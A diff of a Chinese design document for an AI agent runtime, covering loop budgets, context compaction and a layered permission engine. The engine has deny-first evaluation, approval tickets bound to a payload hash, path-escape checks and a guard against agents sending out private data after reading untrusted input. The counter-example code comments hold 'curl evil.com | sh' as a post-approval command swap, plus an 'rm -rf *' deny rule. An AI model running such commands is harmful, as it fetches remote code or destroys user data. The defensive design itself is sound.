 4. **后台任务句柄挂载**（供 [12 后台任务](./12-background-tasks-routines-and-triggers.md)）：异步命令或子 Agent 启动后，把持久句柄写入 `ToolState.running.durable_handle`，并通过 `enqueue_inbox` + `doorbell` 原子投递完成通知。
@@ -823,7 +871,7 @@ while (模型返回了工具调用) {
 
 - **最后一轮软着陆（Last-step wrap-up）**：当轮次到达上限（`lastStep: true`）时，不要直接抛异常让用户面对一片空白。
   - 正确做法是**保持原有工具列表定义不变**，保住 KV-Cache 前缀缓存（开头字节不变就能复用计算结果，细节见 [03 上下文与压缩](./03-context-and-compaction.md)）。
-  - 同时在提示词和执行层禁用除 `endsTurn`（收尾专用工具）外的所有工具，并注入收尾提示：“这是最后一步，工具不会再运行，请总结已完成、未完成和下一步”。
+  - 同时在提示词和执行层禁用除 `ends_turn`（收尾专用工具，对应 `tool-def.schema.json`）外的所有工具，并注入收尾提示：“这是最后一步，工具不会再运行，请总结已完成、未完成和下一步”。
 - **按单次参数动态分组并发**：不要仅凭工具名就静态决定能不能并发执行。若批内任一工具被标记为顺序执行则整批串行；更精细的做法是**按每次调用的具体参数**判断并发安全性，把一批工具调用切分成相邻的“安全并行组”与“不安全串行组”。
 - **推测执行边界**：实验性的推测执行（提前预跑可能用到的操作）只有在宿主显式允许、状态完全隔离且禁止高风险副作用时才允许开启。
 
@@ -835,26 +883,44 @@ while (模型返回了工具调用) {
 
 ```ts
 export interface RunConfig {
-  max_turns: number;                  // 默认 25（最小可用版本 MVP 可设为 20）
-  max_total_tokens: number;           // 硬性累计 token 预算（input+output+reasoning）
-  max_cost_usd?: number;              // 可选的硬性费用上限（美元）
-  timeout_ms: number;                 // 整次运行总超时
-  max_verify_retries: number;         // before_stop 验收重试上限，默认 3（独立于 max_turns 计数）
+  mode: "normal" | "plan_readonly";   // 正常模式 / 只读规划模式
+  unattended?: boolean;               // true 时 ask 自动失败关闭转为 deny
+  budgets: {
+    max_turns: number;                // 默认 25（最小可用版本 MVP 可设为 20）
+    max_total_tokens: number;         // 硬性累计 token 预算（input+output+reasoning）
+    max_cost_usd?: number | null;     // 可选的硬性费用上限（美元）
+    timeout_ms: number;               // 整次运行总超时
+    max_verify_retries: number;       // before_stop 验收重试上限，默认 3（独立于 max_turns 计数）
+    max_tokens_recovery_limit?: number; // 默认 3：无工具调用的 length 截断恢复催促上限
+  };
+  compaction: {
+    context_window_tokens: number;    // 默认 128000
+    reserve_share: number;            // 默认 0.15
+    reserve_min_tokens: number;       // 默认 16000
+    keep_recent_tokens: number;       // 默认 20000
+    summary_output_tokens: number;    // 默认 8192
+  };
   loop_detection: {
     soft_threshold: number;           // 默认 3：注入提醒
     hard_threshold: number;           // 默认 5：强制中止
+    max_consecutive_tool_errors: number; // 默认 5：工具错误连败熔断
+    enable_last_step_wrapup?: boolean;
   };
-  max_consecutive_tool_errors: number;// 默认 5：工具错误连败熔断
-  cooperative_stop_ms: number;        // 默认 5_000：协作式取消宽限期
-  stream_delta_batch_ms: number;      // 默认 100：流式增量合批落盘周期（避免逐字写库）
-  max_tokens_recovery_limit: number;  // 默认 3：无工具调用的 length 截断恢复催促上限
-  mode: "normal" | "plan_readonly";   // 正常模式 / 只读规划模式
+  kv_cache: {
+    freeze_prefix: boolean;           // 默认 true
+    canonical_tool_sorting: boolean;  // 默认 true
+  };
+  streaming?: {
+    delta_batch_ms?: number;          // 默认 100：流式增量合批落盘周期（避免逐字写库）
+    cooperative_stop_ms?: number;     // 默认 5_000：协作式取消宽限期
+  };
   retry_policy: {
     max_retries: number;              // 默认 3
     base_delay_ms: number;            // 默认 1000
     max_delay_ms: number;             // 默认 15000
     retry_after_cap_ms: number;       // 默认 60000
     timeout_max_retries: number;      // 默认 2（可配置 2–3）
+    retry_tls_errors?: false;
   };
 }
 
@@ -1008,7 +1074,7 @@ function run_session(scope, session_id, config, initial_input?):
         if budget_err != null:
           return finalize(scope, claim, "budget_exceeded", budget_err)
 
-        is_last_step = (turns >= config.max_turns)
+        is_last_step = (turns >= config.budgets.max_turns)
         if is_last_step and not last_step_attempted:
           last_step_attempted = true
           // 最后一轮软着陆：保留原 tools 数组（保住 KV-Cache），但在提示与执行层禁用工具！
@@ -1027,7 +1093,7 @@ function run_session(scope, session_id, config, initial_input?):
         steer_abort = new AbortController()
         call_signal = AbortSignal.any([run_abort.signal, steer_abort.signal])
         resp = call_model_with_retry(model_adapter, prepared_req, call_signal, config.retry_policy,
-          on_stream_event = (ev) => stream_assembler.handle(ev, batch_ms=config.stream_delta_batch_ms))
+          on_stream_event = (ev) => stream_assembler.handle(ev, batch_ms=config.streaming.delta_batch_ms))
 
         // 若因 steer 打断，直接丢弃半截请求，回到内层顶部吸收最新消息
         if steer_abort.signal.aborted and not run_abort.signal.aborted:
@@ -1054,7 +1120,7 @@ function run_session(scope, session_id, config, initial_input?):
             continue
           // 无工具调用时的 length 恢复催促
           max_tokens_recoveries += 1
-          if max_tokens_recoveries <= config.max_tokens_recovery_limit:
+          if max_tokens_recoveries <= config.budgets.max_tokens_recovery_limit:
             context.append_system_reminder("Response reached max output tokens. Continue concisely from where you stopped.")
             continue
           return finalize(scope, claim, "failed", "max_tokens_exhausted")
@@ -1069,7 +1135,7 @@ function run_session(scope, session_id, config, initial_input?):
           if verify.passed:
             break  // 跳出内层，检查外层 follow_up 队列
           verify_retries += 1
-          if verify_retries > config.max_verify_retries:
+          if verify_retries > config.budgets.max_verify_retries:
             return finalize(scope, claim, "failed", "verification_failed: " + verify.feedback)
           context.append_system_reminder("验收未通过，请修正：" + verify.feedback)
           continue
@@ -1105,7 +1171,7 @@ function run_session(scope, session_id, config, initial_input?):
               storage.append_event_fenced(claim.fencing_token, { type: "tool.late_receipt", payload: r })
             context.append_tool_result(r)
             consecutive_tool_errors = r.is_error ? consecutive_tool_errors + 1 : 0
-          if consecutive_tool_errors >= config.max_consecutive_tool_errors:
+          if consecutive_tool_errors >= config.loop_detection.max_consecutive_tool_errors:
             return finalize(scope, claim, "loop_detected", "Consecutive tool errors reached limit")
 
         // 轮内边界：检查高优先级 steer 插话
@@ -1127,7 +1193,7 @@ function finalize_abort(scope, claim, reason):
   if reason.kind == "user_cancel":
     // 1. 发送协作取消信号，给运行中的工具 5s 自行收尾
     active_tools.signal_cooperative_cancel()
-    wait_up_to(config.cooperative_stop_ms, active_tools.all_done)
+    wait_up_to(config.streaming.cooperative_stop_ms, active_tools.all_done)
     // 2. 超时仍未退出 → 强制中断
     active_tools.force_interrupt_remaining()
     // 3. 所有未完成工具统一写入 error(aborted)，释放认领
@@ -1201,7 +1267,7 @@ async function badLoop() {
 // ✅ 3. LoopDetectionTracker 软 3 次告警、硬 5 次升级中止
 // ✅ 4. 最后一轮禁用工具产出可读总结，而非硬报错
 const prepared = await prepareModelRequest(context, isLastStep);
-const resp = await issueWithRetry(prepared, callSignal, retryPolicy);
+const resp = await issueWithRetry(prepared, callSignal, config.retry_policy);
 if (resp.finish_reason === "length" && resp.tool_calls.length > 0) {
   rejectEntireBatch(resp.tool_calls, "length_truncated");
   continue;
@@ -1519,7 +1585,7 @@ function compact_context(ctx, model_adapter, storage, overflow_recovery = false)
   // Stage 1：确定性旧工具输出裁剪（零 LLM 成本，绝不拆散 tool_call/tool_result 配对）
   pruned_count = prune_old_tool_outputs(ctx.messages[0 .. cut_idx - 1], storage, keep_chars=500)
   if not overflow_recovery and not should_compact(estimate_context_tokens(ctx.messages), ctx.budget):
-    storage.append_event("compaction.completed", { stage: "stage1_prune_only", pruned_count, covered_through_seq: ctx.messages[cut_idx - 1].seq })
+    storage.append_event("compaction.completed", { strategy: "stage1_prune_only", pruned_count, covered_through_seq: ctx.messages[cut_idx - 1].seq })
     return CompactionResult(ok=true, stage="stage1")
 
   // Stage 2：同前缀结构化摘要（沿用 frozen_prefix，末尾追加 compaction-prompt.md）
@@ -1757,7 +1823,7 @@ function onModeChange(ctx: ContextManager, nextMode: "normal" | "plan_readonly")
 ### 2.4 `override` 与 `fallback` 双层语义：持久化 `allow` 绝不能覆盖 `deny`
 
 - **双层规则严格分离**：
-  - **`override(base, next)`（覆盖层）**：按 `managed → default → agent → session` 顺序走 `last-match-wins`（后面的规则覆盖前面的），其中托管级 `managed` 的 `deny` 永远锁定不可覆盖。
+  - **`override(base, next)`（覆盖层）**：按 `managed → default → agent → session` 分层评估，但 **`deny` 永远拥有最高短路权**——只要任意层（包括 `managed`、`default`、`agent`、`session` 及任何附加规则集合）存在一条匹配当前工具与资源且 `action == "deny"` 的规则，就立即返回 `deny`，不可被任何更低或更高优先级的 `allow`/`ask` 覆盖。`priority` 或 `last-match`（后面的规则覆盖前面的）**只用于在确认没有任何 `deny` 匹配后**区分 `ask` 与 `allow`。
   - **`fallback(base, secondary)`（兜底层）**：**仅在 `base` 返回 `ask` 或未命中时**，才去查用户保存的持久化授权 `saved_approvals`；**它绝不能覆盖 `base` 里明确写下的 `deny` 或 `allow`**。
 - **偏序格（Lattice）合并**：简单说就是一条严格的优先级顺序 **`deny > ask > allow`**。一次调用涉及多个文件/资源时，只要有一个是 `deny` 整体就是 `deny`；没有 `deny` 但有 `ask`，整体就是 `ask`；全部是 `allow` 才放行。未命中默认返回 `ask`；无人值守（`unattended`）场景下，`ask` 自动收紧为 `deny`。
 - **显式授权动作（`explicit_only`）**：例如 `external_send`、`publish_artifact`、`handoff`、`deploy_prod`、`secret_access`，通配符 `"*" -> allow` 对它们**无效**，必须有规则点名该动作才能放行。
@@ -1765,13 +1831,15 @@ function onModeChange(ctx: ContextManager, nextMode: "normal" | "plan_readonly")
 - **防 TOCTOU 审批绑定**：审批票据必须绑定精确的内容快照/Payload Hash、主体、目标、范围和策略版本；参数或策略只要有一点变化，旧审批立刻作废。
 
 ```text
-规则裁决流程：
-1. managed 层命中 deny? ────是────▶ 直接 deny（不可覆盖）
-2. 沿 managed → default → agent → session 计算 base（override 覆盖链）
-3. base == "ask"? ────是────▶ 查 saved_approvals（fallback 兜底层；若命中 allow 才升级）
-                  └─否────▶ 保持 base（saved_approvals 无权推翻 deny/allow！）
-4. 多资源按偏序格合并：deny > ask > allow
-5. 最终仍是 ask? ────▶ 核销双匹配审批票据（payload_hash + policy_version），无人值守则直接 deny
+规则裁决流程（严格遵守 deny > ask > allow，任何 deny 必须在 ask / allow 之前短路返回）：
+1. 资源规范化与不可覆盖硬拒绝：路径逃逸 / 符号链接越界、受保护路径、Plan 只读模式拦截、系统不变量 → 命中立即 deny
+2. 显式 deny 检查（全作用域）：managed/policy 显式 deny（immutable）→ 其他更低作用域（default → agent → session）显式 deny → 任意命中立即短路返回 deny
+   （无人值守模式下命中致命三要素亦属硬拒绝，在此阶段直接返回 deny）
+3. 确认没有任何 deny 匹配后，才评估 ask 条件：致命三要素/污点升级（非无人值守）、策略 ask、explicit_only 动作未获点名授权、工具默认 ask
+   - 若为普通策略 ask，可查 saved_approvals（fallback 兜底层；仅能结算 ask，绝不能覆盖 deny/allow，也不能跳过致命三要素显式审批）
+   - 若仍需 ask：核销双匹配审批票据 ApprovalBinding（payload_hash + policy_version + expires_at）；无人值守则直接 deny
+4. 确认既无 deny 也无 ask 后，才评估 allow（策略/会话/持久化 allow）
+5. 默认兜底失败关闭（ask；无人值守时转 deny），绝不静默 allow
 ```
 
 ### 2.5 应用层规则不是边界终点：操作系统沙箱 + 致命三要素 + 三层解耦
@@ -1793,127 +1861,211 @@ function onModeChange(ctx: ContextManager, nextMode: "normal" | "plan_readonly")
 
 工具定义必须严格符合 [`../assets/tool-def.schema.json`](../assets/tool-def.schema.json)。
 
-> **字段映射说明**：下文为方便阅读简写 `read` / `write`，在实际 [`../assets/tool-def.schema.json`](../assets/tool-def.schema.json) 中对应枚举值为 **`read_only` / `mutating`**（`external` 和 `destructive` 同名）。
+> **唯一真相来源与字段映射说明**：[`../assets/tool-def.schema.json`](../assets/tool-def.schema.json) 与 [`../assets/permission-rule.schema.json`](../assets/permission-rule.schema.json) 是数据结构唯一真相来源。下表 `risk_level` 枚举值严格采用 Schema 定义的 **`read_only` / `mutating` / `external` / `destructive`**（不再使用 `read` / `write` 简写）。
 
 | 分组 | 工具名 | `risk_level` | 并发策略 | 截断方向 | 核心职责（单一职责） |
 | --- | --- | --- | --- | --- | --- |
-| 文件读 | `read_file` | `read`（`read_only`） | 可并行 | `head` | 按行范围读文件（带行号、拒绝二进制乱码） |
-| 文件写 | `write_file` | `write`（`mutating`） | 按路径互斥 | `head_tail` | 全量新建/覆写文件（原子写入：先写临时文件再整体改名，防写一半损坏） |
-| 文件改 | `edit_file` | `write`（`mutating`） | 按路径互斥 | `head_tail` | `old_string/new_string` 精确替换（多级归一化 + `missHint`） |
-| 批量补丁 | `apply_patch`（可选） | `write`（`mutating`） | 串行/多路径锁 | `head_tail` | 旗舰推理模型可选的多文件补丁（轻量小模型默认不启用） |
-| 通用搜索 | `glob` / `grep` / `list_dir` | `read`（`read_only`） | 可并行 | `head` | 文件定位与文本检索（尊重 `.gitignore`、单行限 `500` chars） |
-| 命令执行 | `shell` | `destructive`* | 默认串行 | `tail` / `head_tail` | 沙箱内运行命令（PGID 清理 + 超时 + 管道排空） |
-| 产物取回 | `read_artifact` | `read`（`read_only`） | 可并行 | `head` | 按 offset/limit 取回被截断落盘的大输出 |
-| 技能加载 | `load_skill` | `read`（`read_only`） | 可并行 | `head` | 按需加载 `SKILL.md` 正文与目录引用（见 [06 记忆与 Skills](./06-memory-skills-and-knowledge.md)） |
-| 交互阻塞 | `ask_user` | `read`（`read_only`） | 独占暂停 | `head` | 唯一结构化提问工具，阻塞等待用户响应 |
+| 文件读 | `read_file` | `read_only` | `parallel_safe` | `head` | 按行范围读文件（带行号、拒绝二进制乱码） |
+| 文件写 | `write_file` | `mutating` | `per_resource_lock` | `head_tail` | 全量新建/覆写文件（原子写入：先写临时文件再整体改名，防写一半损坏） |
+| 文件改 | `edit_file` | `mutating` | `per_resource_lock` | `head_tail` | `old_string/new_string` 精确替换（多级归一化 + `missHint`） |
+| 批量补丁 | `apply_patch`（可选） | `mutating` | `sequential` / 多路径锁 | `head_tail` | 旗舰推理模型可选的多文件补丁（轻量小模型默认不启用） |
+| 通用搜索 | `glob` / `grep` / `list_dir` | `read_only` | `parallel_safe` | `head` | 文件定位与文本检索（尊重 `.gitignore`、单行限 `500` chars） |
+| 命令执行 | `shell` | `destructive`* | `sequential` | `tail` / `head_tail` | 沙箱内运行命令（PGID 清理 + 超时 + 管道排空） |
+| 产物取回 | `read_artifact` | `read_only` | `parallel_safe` | `head` | 按 offset/limit 取回被截断落盘的大输出 |
+| 技能加载 | `load_skill` | `read_only` | `parallel_safe` | `head` | 按需加载 `SKILL.md` 正文与目录引用（见 [06 记忆与 Skills](./06-memory-skills-and-knowledge.md)） |
+| 交互阻塞 | `ask_user` | `read_only` | `exclusive_pause` | `head` | 唯一结构化提问工具，阻塞等待用户响应 |
 
 - \* `shell` 的风险等级必须**按每次调用的具体命令资源与沙箱策略动态判定**，不能静态标成只读。
 - 高风险外部动作（如 `send_email`、`publish_artifact`）必须作为 `risk_level: "external"` 且 `explicit_only: true` 的独立工具注册，并与草稿工具（`create_draft`）分开。
 - 分页类工具返回的 `next_cursor`（分页游标）必须绑定 `(tenant_id, filter_hash, snapshot_id)`；游标失效时明确报错，并丢弃不完整的聚合结果。
 - 异步长任务的返回值必须明确区分 `"accepted" | "completed" | "partial_success"`。
 
-### 3.2 核心数据结构（语言无关接口）
+### 3.2 核心数据结构（严格对齐 `permission-rule.schema.json`）
+
+> **契约说明**：下方 `PermissionRule` 与 `ApprovalBinding` 严格对齐 [`../assets/permission-rule.schema.json`](../assets/permission-rule.schema.json)（`additionalProperties: false`，落盘/传输 JSON 一律使用 `snake_case`）。注意区分：**`PermissionDecision` 是权限裁决函数的运行时返回结果，不是 `PermissionRule` 对象**，其裁决字段命名为 `decision`，避免与规则对象上的 `action` 混淆。
 
 ```ts
-export type PermissionEffect = "allow" | "deny" | "ask";
+export type PermissionAction = "allow" | "deny" | "ask";
+export type PermissionScope = "policy" | "session" | "persistent";
 export type RuleSource = "managed" | "default" | "agent" | "session" | "saved_approval";
 export type TaintFlag = "read_private" | "saw_untrusted";
 
+export interface Constraint {
+  resource_pattern?: string;   // glob（默认） / "prefix:<cmd>" / "regex:<expr>"
+  case_insensitive?: boolean;
+  allowed_paths?: string[];
+  denied_paths?: string[];
+  restrict_to_workspace?: boolean;
+  allowed_domains?: string[];
+  arg_constraints?: Record<string, {
+    equals?: unknown;
+    in?: unknown[];
+    not_in?: unknown[];
+    max_number?: number;
+    min_number?: number;
+    regex?: string;
+  }>;
+}
+
+export interface ApprovalBinding {
+  approval_id: string;         // 匹配 ^apr_[A-Za-z0-9_-]+$
+  session_id: string;
+  tool_call_id: string;
+  tool_name: string;
+  resources?: string[];
+  payload_hash: string;        // SHA-256(canonical_json({ tool_name, normalized_args, resolved_resources, policy_version }))
+  policy_version: number;      // >= 1；规则版本变更后旧审批自动失效
+  requirement_version?: number;
+  actor_id: string;
+  scope: "once" | "session" | "persistent";
+  explicit_only?: boolean;
+  expires_at: number;          // epoch ms (>= 0)
+  resolved_at?: number;
+}
+
 export interface PermissionRule {
   id: string;
-  action: string;              // glob（通配符），如 "read_file" | "edit_file" | "shell" | "external_send" | "*"
-  resource: string;            // glob / prefix:（前缀） / regex:（正则），如 ".env*" | "prefix:git status" | "regex:^rm\\s+-rf"
-  effect: PermissionEffect;
-  source: RuleSource;
-  policyVersion: number;
+  scope: PermissionScope;      // "policy" | "session" | "persistent"
+  source?: RuleSource;         // managed 的 deny 不可覆盖；saved_approval 仅兜底结算 ask
+  action: PermissionAction;    // "allow" | "deny" | "ask"
+  tool_pattern: string;        // 精确工具名或 glob，如 "read_file" | "edit_file" | "shell" | "*"
+  constraints?: Constraint;    // 资源模式放在 constraints.resource_pattern
+  priority: number;            // 0..10000；同层值越大越优先，平局按 deny > ask > allow
+  immutable?: boolean;         // true 时低作用域不可覆盖（通常用于 managed deny）
+  explicit_only?: boolean;     // true 时通配符 "*" allow 规则无效
+  policy_version: number;      // >= 1
+  reason?: string;
+  approval_binding?: ApprovalBinding;
+  expires_at?: number | null;
+  created_at?: number;
 }
 
-export interface ApprovalRecord {
-  approvalId: string;
-  sessionId: string;
-  toolCallId: string;
-  toolName: string;
-  payloadHash: string;         // SHA-256(canonical_json({ toolName, normalizedArgs, resolvedResources }))
-  policyVersion: number;       // 规则版本变更后旧审批自动失效
-  actorId: string;
-  scope: "once" | "session";
-  expiresAt: number;
+// 运行时裁决返回结果（注意：不是 PermissionRule 持久化对象！）
+export interface PermissionDecision {
+  decision: PermissionAction;  // "allow" | "deny" | "ask"
+  reason: string;
+  payload_hash?: string;
+  policy_version?: number;
+  approval_id?: string;
+  require_explicit_hash?: boolean;
 }
 
+// 纯运行时上下文对象（不直接对应持久化 JSON Schema；与持久化层对接时字段一对一映射为 snake_case）
 export interface ToolExecutionContext {
-  sessionId: string;
-  tenantId: string;
-  workspaceRoot: string;       // 启动时已用 realpath 解析为真实绝对路径
+  session_id: string;
+  tenant_id: string;
+  workspace_root: string;      // 启动时已用 realpath 解析为真实绝对路径
   mode: "normal" | "plan_readonly";
   unattended: boolean;
   taint: Set<TaintFlag>;
-  policyVersion: number;
+  policy_version: number;
   signal: AbortSignal;
   sandbox: SandboxDriver;
-  secretBroker: SecretBroker;  // 仅在执行瞬间注入环境变量/代理，绝不暴露给 LLM
+  secret_broker: SecretBroker; // 仅在执行瞬间注入环境变量/代理，绝不暴露给 LLM
 }
 ```
 
-### 3.3 统一权限裁决与审批绑定伪代码（含防 TOCTOU）
+### 3.3 统一权限裁决与审批绑定伪代码（严格 `deny > ask > allow` + 防 TOCTOU）
 
 ```text
 const EXPLICIT_ONLY_ACTIONS = {"external_send", "publish_artifact", "handoff", "deploy_prod", "secret_access"}
-const PLAN_BLOCKED_RISK     = {"write", "external", "destructive"} // 其中 "write" 对应 Schema 中的 "mutating"
+const PLAN_BLOCKED_RISK     = {"mutating", "external", "destructive"} // 与 tool-def.schema.json 枚举一致
 
 function evaluate_permission(def, raw_args, ctx, policy_store, approval_store) -> PermissionDecision:
-  // 1. 提取并规范化全部受影响资源（路径必须经过 resolve_safe_path；Shell 提取命令串及可静态识别的路径）
-  resources = extract_and_canonicalize_resources(def, raw_args, ctx.workspaceRoot)
+  // === 阶段 1：提取并规范化全部受影响资源 + 不可覆盖硬拒绝 ===
+  resources = extract_and_canonicalize_resources(def, raw_args, ctx.workspace_root)
   if resources.has_escape_error:
-    return { effect: "deny", reason: "path_escape_or_symlink_outside_workspace" }
+    return { decision: "deny", reason: "path_escape_or_symlink_outside_workspace" }
 
-  // 2. 不可覆盖的硬边界：Plan 只读模式 + 托管级 managed deny
+  if hits_protected_path(resources.list, ctx.protected_paths):
+    return { decision: "deny", reason: "protected_path_immutable" }
+
   if ctx.mode == "plan_readonly" and def.risk_level in PLAN_BLOCKED_RISK:
     // 若是 shell 且业务配置了只读命令白名单守卫，可在此做严格语法树（AST）/前缀判定，否则一律 deny
     if not is_verified_readonly_command(def, raw_args):
-      return { effect: "deny", reason: "blocked_by_plan_readonly_mode" }
+      return { decision: "deny", reason: "blocked_by_plan_readonly_mode" }
 
-  // 3. 致命三要素（Lethal Trifecta）代码级硬拦截
-  if def.risk_level == "external" and ("saw_untrusted" in ctx.taint) and ("read_private" in ctx.taint):
-    return { effect: ctx.unattended ? "deny" : "ask", reason: "lethal_trifecta_guard", require_explicit_hash: true }
+  if violates_system_invariant(def, raw_args, ctx):
+    return { decision: "deny", reason: "system_invariant_violation" }
 
-  // 4. 计算精确 Payload Hash（用于审批核验与防 TOCTOU）
+  // 计算精确 Payload Hash（用于审批核验与防 TOCTOU，包含 policy_version）
   payload_hash = sha256(canonical_json({
-    tool: def.name, args: raw_args, resources: resources.list, policy_version: ctx.policyVersion
+    tool_name: def.name,
+    normalized_args: raw_args,
+    resolved_resources: resources.list,
+    policy_version: ctx.policy_version
   }))
 
-  // 5. 多资源合并（偏序格：deny > ask > allow）
-  effects = []
-  for res in (resources.list if non_empty else ["*"]):
-    // 层 A（override）：managed -> default -> agent -> session（last-match-wins；managed 的 deny 锁定不可覆盖）
-    managed_deny = any(r.source == "managed" and r.effect == "deny" and match_rule(r, def.name, res)
-                       for r in policy_store.managed_rules)
-    if managed_deny:
-      return { effect: "deny", reason: "managed_deny_immutable" }
+  target_resources = (resources.list if non_empty else ["*"])
 
-    base = evaluate_override_chain(policy_store.override_layers, def.name, res, EXPLICIT_ONLY_ACTIONS)
-    // 层 B（fallback）：持久化 saved_approvals 仅当 base == "ask" 时生效！绝不能覆盖 deny 或 allow
-    if base == "ask":
-      saved = evaluate_saved_approvals(policy_store.saved_approvals, def.name, res, EXPLICIT_ONLY_ACTIONS)
-      if saved == "allow":
-        base = "allow"
-    effects.append(base)
+  // === 阶段 2：全作用域显式 deny 短路（必须先于任何 ask 或 allow！） ===
+  // 2a. 策略级（managed / scope == "policy" / immutable）显式 deny
+  for res in target_resources:
+    if any((r.source == "managed" or r.scope == "policy" or r.immutable)
+           and r.action == "deny" and match_rule(r, def.name, res, raw_args)
+           for r in policy_store.policy_rules):
+      return { decision: "deny", reason: "policy_deny_immutable", payload_hash: payload_hash, policy_version: ctx.policy_version }
 
-  final_effect = merge_lattice(effects)   // "deny" in effects -> "deny"; else if "ask" -> "ask"; else "allow"
+  // 2b. 其他更低作用域（default -> agent -> session，以及 policy_rules 之外的任何规则集合）的显式 deny
+  // 关键原则：deny 的判定必须是“存在即拒绝”，绝不依赖 last-match 或 priority 的返回值！
+  all_non_policy_rules = flatten(policy_store.override_layers) + list(policy_store.extra_rule_sets ?? [])
+  for res in target_resources:
+    if any(r.action == "deny" and match_rule(r, def.name, res, raw_args)
+           for r in all_non_policy_rules):
+      // 只要任意作用域存在匹配且 action == "deny" 的规则，立即短路返回 deny，绝不进入 ask/allow 阶段！
+      return { decision: "deny", reason: "explicit_deny_matched", payload_hash: payload_hash, policy_version: ctx.policy_version }
 
-  // 6. 精确审批票据核销（防 TOCTOU：payload_hash 与 policy_version 必须双匹配）
-  if final_effect == "ask":
-    ticket = approval_store.consume_matching(ctx.sessionId, def.name, payload_hash, ctx.policyVersion)
-    if ticket != null and ticket.expiresAt > now():
-      return { effect: "allow", reason: "approved_ticket_matched", approval_id: ticket.approvalId }
+  // 确认没有任何 deny 匹配后，override 链仅用于后续区分 ask 与 allow（同层按 priority 升序，平局按 ask > allow）
+  override_actions = []
+  for res in target_resources:
+    act = evaluate_override_chain(policy_store.override_layers, def.name, res, raw_args, EXPLICIT_ONLY_ACTIONS)
+    override_actions.append((res, act))
+
+  // 2c. 致命三要素在无人值守模式下本质属于硬拒绝，在此阶段直接返回 deny，保证不会被后续逻辑改成 allow/ask
+  has_lethal_trifecta = (def.risk_level == "external") and ("saw_untrusted" in ctx.taint) and ("read_private" in ctx.taint)
+  if has_lethal_trifecta and ctx.unattended:
+    return { decision: "deny", reason: "lethal_trifecta_unattended_deny", payload_hash: payload_hash, policy_version: ctx.policy_version }
+
+  // === 阶段 3：确认没有任何 deny 匹配后，才评估 ask 触发条件 ===
+  // 3a. 非无人值守下的致命三要素/污点升级：强制人工审批（不接受 saved_approval 自动免批）
+  if has_lethal_trifecta:
+    ticket = approval_store.consume_matching(ctx.session_id, def.name, payload_hash, ctx.policy_version)
+    if ticket != null and ticket.expires_at > now():
+      return { decision: "allow", reason: "lethal_trifecta_approved_ticket_matched", approval_id: ticket.approval_id, payload_hash: payload_hash, policy_version: ctx.policy_version }
+    return { decision: "ask", reason: "lethal_trifecta_guard", require_explicit_hash: true, payload_hash: payload_hash, policy_version: ctx.policy_version }
+
+  // 3b. 策略 ask / 工具默认 ask / explicit_only 未获点名 allow / 未命中默认 fail-closed ask
+  needs_ask = false
+  for (res, act) in override_actions:
+    if act == "ask" or act == null:
+      // fallback 层：持久化 saved_approval 仅在普通策略 ask/未命中时尝试结算，绝不覆盖 deny 或 allow
+      saved = evaluate_saved_approvals(policy_store.saved_approvals, def.name, res, raw_args, EXPLICIT_ONLY_ACTIONS)
+      if saved != "allow":
+        needs_ask = true
+        break
+
+  if needs_ask:
+    ticket = approval_store.consume_matching(ctx.session_id, def.name, payload_hash, ctx.policy_version)
+    if ticket != null and ticket.expires_at > now():
+      return { decision: "allow", reason: "approved_ticket_matched", approval_id: ticket.approval_id, payload_hash: payload_hash, policy_version: ctx.policy_version }
     if ctx.unattended:
-      return { effect: "deny", reason: "unattended_ask_converted_to_deny" }
-    return { effect: "ask", reason: "policy_requires_approval", payload_hash: payload_hash, policy_version: ctx.policyVersion }
+      return { decision: "deny", reason: "unattended_ask_converted_to_deny", payload_hash: payload_hash, policy_version: ctx.policy_version }
+    return { decision: "ask", reason: "policy_requires_approval", payload_hash: payload_hash, policy_version: ctx.policy_version }
 
-  return { effect: final_effect, reason: "policy_evaluated", payload_hash: payload_hash }
+  // === 阶段 4：确认既无 deny 也无 ask 后，才评估并返回 allow ===
+  if all(act == "allow" for (_, act) in override_actions) and len(override_actions) > 0:
+    return { decision: "allow", reason: "policy_allowed", payload_hash: payload_hash, policy_version: ctx.policy_version }
 
-// match_rule 支持三类模式：通配符 glob（默认）、prefix:（前缀）、regex:（编译后带超时保护）
-// 路径匹配前按 OS 语义做大小写归一化（Windows/macOS 统一 lowercase；POSIX 检查容器大小写敏感标记）
-// 显式授权保护：若 action in EXPLICIT_ONLY_ACTIONS，忽略 rule.action == "*" 的 allow 规则
+  // === 阶段 5：默认兜底失败关闭（绝不静默 allow） ===
+  if ctx.unattended:
+    return { decision: "deny", reason: "default_fail_closed_unattended", payload_hash: payload_hash, policy_version: ctx.policy_version }
+  return { decision: "ask", reason: "default_fail_closed", payload_hash: payload_hash, policy_version: ctx.policy_version }
+
+// match_rule(rule, tool_name, res, raw_args)：
+//   1. rule.tool_pattern 匹配 tool_name（精确名或 glob；若 explicit_only，忽略 tool_pattern == "*" 的 allow 规则）
+//   2. 若 rule.constraints 存在，校验 constraints.resource_pattern（glob 默认 / prefix: / regex:）、
+//      allowed_paths / denied_paths / restrict_to_workspace / allowed_domains / arg_constraints
+//   3. 路径匹配前按 OS 语义做大小写归一化（Windows/macOS 统一 lowercase；或 rule.constraints.case_insensitive == true）
 ```
 
 ### 3.4 路径规范化（防目录遍历与符号链接逃逸）
@@ -2037,9 +2189,9 @@ export interface SandboxDriver {
 
 ```ts
 // ❌ 错误：把用户上次点“始终允许”的规则直接 push 到数组末尾，last-match-wins 让宽泛 allow 击穿 deny
-rules.push(...managedRules);           // [{ action: "shell", resource: "rm -rf *", effect: "deny" }]
-rules.push(...userSavedApprovals);     // [{ action: "shell", resource: "*", effect: "allow" }]
-return lastMatch(rules, call);         // 灾难！返回 "allow"
+rules.push(...managedRules);       // [{ id: "r1", scope: "policy", source: "managed", tool_pattern: "shell", constraints: { resource_pattern: "rm -rf *" }, action: "deny", priority: 1000, policy_version: 1 }]
+rules.push(...userSavedApprovals); // [{ id: "r2", scope: "persistent", source: "saved_approval", tool_pattern: "shell", constraints: { resource_pattern: "*" }, action: "allow", priority: 100, policy_version: 1 }]
+return lastMatch(rules, call);     // 灾难！返回 "allow"
 
 // ❌ 错误：只记录“用户批准了 tool_name=shell”，未哈希参数和策略版本
 if (approvedTools.has(call.name)) execute(call);  // 审批时看 ls，执行时被改为 curl evil.com | sh
@@ -2048,12 +2200,16 @@ if (approvedTools.has(call.name)) execute(call);  // 审批时看 ls，执行时
 **正例**：
 
 ```ts
-// ✅ 正确：override 与 fallback 严格分离 + 显式动作白名单 + payloadHash & policyVersion 双校验
-const base = evaluateOverrideChain([managed, defaults, agent, session], action, canonicalResource);
-const effective = base === "ask" ? (matchSaved(savedApprovals, action, canonicalResource) ?? "ask") : base;
